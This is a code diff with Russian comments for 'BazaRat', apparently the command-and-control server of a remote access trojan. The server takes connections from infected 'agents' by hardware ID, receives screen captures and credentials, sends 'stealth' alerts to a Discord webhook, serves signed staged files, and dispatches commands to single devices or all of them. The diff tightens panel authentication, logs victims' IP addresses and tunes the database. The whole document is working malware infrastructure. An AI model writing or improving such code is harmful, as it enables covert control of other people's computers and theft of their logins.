@@ -4,7 +4,7 @@ Flask + Flask-SocketIO, деплой на Render.
 Все уведомления — только в Discord Webhook.
 """
 
-# FIX #3: eventlet удалён — SocketIO работает в threading-режиме без monkey_patch
+# eventlet НЕ используется. Запуск: gunicorn -k gthread --threads 8 app:app
 
 import os
 import io
@@ -49,7 +49,7 @@ MAX_LOGS_PER_AGENT = 4000
 DISCORD_FILE_MB = int(os.environ.get("DISCORD_FILE_MB", "8"))
 CLICK_DISCORD_EVERY = int(os.environ.get("CLICK_DISCORD_EVERY", "60"))
 
-ONLINE_WINDOW = 120          # FIX #7: единый порог онлайна (секунды)
+ONLINE_WINDOW = 120
 
 logging.basicConfig(
     level=logging.INFO,
@@ -85,6 +85,8 @@ def conn():
 
 def init_db():
     with conn() as c:
+        c.execute("PRAGMA journal_mode=WAL")
+        c.execute("PRAGMA synchronous=NORMAL")
         c.executescript(
             """
             CREATE TABLE IF NOT EXISTS agents (
@@ -305,6 +307,7 @@ _tokens: dict[str, float] = {}
 _subscriptions: dict[str, set] = {}
 _state_lock = threading.RLock()
 _online_sids: dict[str, str] = {}
+_panel_sids: set = set()
 _last_click_post: dict[str, float] = {}
 
 
@@ -352,7 +355,6 @@ def agent_hostname(hwid: str) -> str:
 
 
 def staged_token(name: str) -> str:
-    """FIX #4: HMAC-подпись имени файла для /staged/<token>/<name>."""
     return hmac.new(SECRET_KEY.encode(), name.encode(), "sha256").hexdigest()[:16]
 
 
@@ -370,7 +372,6 @@ def index():
 
 @app.route("/staged/<token>/<path:name>")
 def staged(token, name):
-    # FIX #4: проверка подписи — без токена 403
     if not hmac.compare_digest(token, staged_token(name)):
         abort(403)
     return send_from_directory(STAGE_DIR, name)
@@ -409,7 +410,6 @@ def api_agents():
 
     out = []
     for r in rows:
-        # FIX #7: порог ONLINE_WINDOW совпадает со snapshot_stats и watchdog
         online = r["online"] and (now() - (r["last_seen"] or 0) < ONLINE_WINDOW)
         out.append({
             "hwid": r["hwid"],
@@ -442,7 +442,6 @@ def api_logs(hwid):
 
 @app.route("/api/chat/<hwid>")
 def api_chat(hwid):
-    """История чата по устройству — для восстановления при переключении."""
     if not panel_token_ok():
         return jsonify(ok=False, error="unauthorized"), 401
     with conn() as c:
@@ -625,7 +624,6 @@ def api_stage():
 
     host = request.headers.get("X-Forwarded-Host") or request.host
     scheme = request.headers.get("X-Forwarded-Proto", request.scheme)
-    # FIX #4: URL содержит HMAC-подпись, без неё /staged отдаёт 403
     url = f"{scheme}://{host}/staged/{staged_token(name)}/{name}"
     log.info("staged %s (%s b)", name, size)
     return jsonify(ok=True, url=url, name=f.filename, size=size)
@@ -645,7 +643,7 @@ def on_connect(auth):
 
     if role == "agent":
         if not check_agent_key(auth.get("key")):
-            log.info("agent rejected: bad key")
+            log.warning("agent rejected: bad key (got %r)", (auth.get("key") or "")[:24])
             return False
         hwid = str(auth.get("hwid") or uuid.uuid4().hex)[:64]
         join_room(hwid)
@@ -656,11 +654,15 @@ def on_connect(auth):
 
     if role == "panel":
         if not valid_token(auth.get("token")):
+            log.warning("panel rejected: bad token (got %r)", (auth.get("token") or "")[:8])
             return False
         join_room("panel")
+        with _state_lock:
+            _panel_sids.add(request.sid)
         emit("hello", {"ok": True})
         return True
 
+    log.warning("connect rejected: unknown role %r", role)
     return False
 
 
@@ -686,7 +688,7 @@ def register_agent(hwid: str, info: dict):
             )
             fresh = True
 
-    log.info("agent online: %s (%s@%s)", hwid, username, hostname)
+    log.info("agent online: %s (%s@%s) ip=%s", hwid, username, hostname, ip)
     socketio.emit("agents_changed", {}, to="panel")
     snapshot_stats()
 
@@ -703,6 +705,7 @@ def register_agent(hwid: str, info: dict):
 def on_disconnect():
     hwid = None
     with _state_lock:
+        _panel_sids.discard(request.sid)
         for h, sid in list(_online_sids.items()):
             if sid == request.sid:
                 hwid = h
@@ -718,6 +721,11 @@ def on_disconnect():
 @socketio.on("agent_hello")
 def on_agent_hello(_data=None):
     pass
+
+
+@socketio.on("ping")
+def on_ping():
+    emit("pong")
 
 
 @socketio.on("screen")
@@ -793,7 +801,6 @@ def on_creds(data):
 
 @socketio.on("agent_log")
 def on_agent_log(data):
-    # FIX #8: stealth-уведомления доходят в Discord — убрано двойное условие
     data = data or {}
     level = data.get("level", "info")
     hwid = data.get("hwid", "?")
@@ -844,7 +851,6 @@ def on_chat(data):
     label = f"📎 {text}" if is_file else text
     db_log(hwid, f"💬 {label}", "chat")
 
-    # сохраняем историю чата
     try:
         with conn() as c:
             c.execute(
@@ -898,7 +904,6 @@ def on_command(data):
         c.execute("INSERT INTO commands (hwid, action, args, ts) VALUES (?,?,?,?)",
                   (hwid, action, json.dumps(payload["args"], ensure_ascii=False), now()))
 
-    # панель отправляет сообщение в чат — сохраняем как "me"
     if action == "chat:msg":
         text = (payload["args"] or {}).get("text", "")
         try:
@@ -928,6 +933,9 @@ def on_command(data):
 
 @socketio.on("broadcast")
 def on_broadcast(data):
+    if request.sid not in _panel_sids:
+        log.warning("broadcast rejected: sid %r not panel", request.sid)
+        return
     data = data or {}
     action = data.get("action")
     if not action:
@@ -948,7 +956,6 @@ def watchdog():
     tick = 0
     while True:
         try:
-            # FIX #7: единый ONLINE_WINDOW
             cutoff = now() - ONLINE_WINDOW
             with conn() as c:
                 c.execute("UPDATE agents SET online=0 WHERE online=1 AND last_seen<?", (cutoff,))
@@ -986,6 +993,6 @@ snapshot_stats()
 threading.Thread(target=watchdog, daemon=True).start()
 
 if __name__ == "__main__":
-    log.info("BazaRat server on 0.0.0.0:%s (discord: %s, eventlet: off)",
+    log.info("BazaRat server on 0.0.0.0:%s (discord: %s, async: threading)",
              PORT, "on" if WEBHOOK_URL else "off")
     socketio.run(app, host="0.0.0.0", port=PORT, allow_unsafe_werkzeug=True)
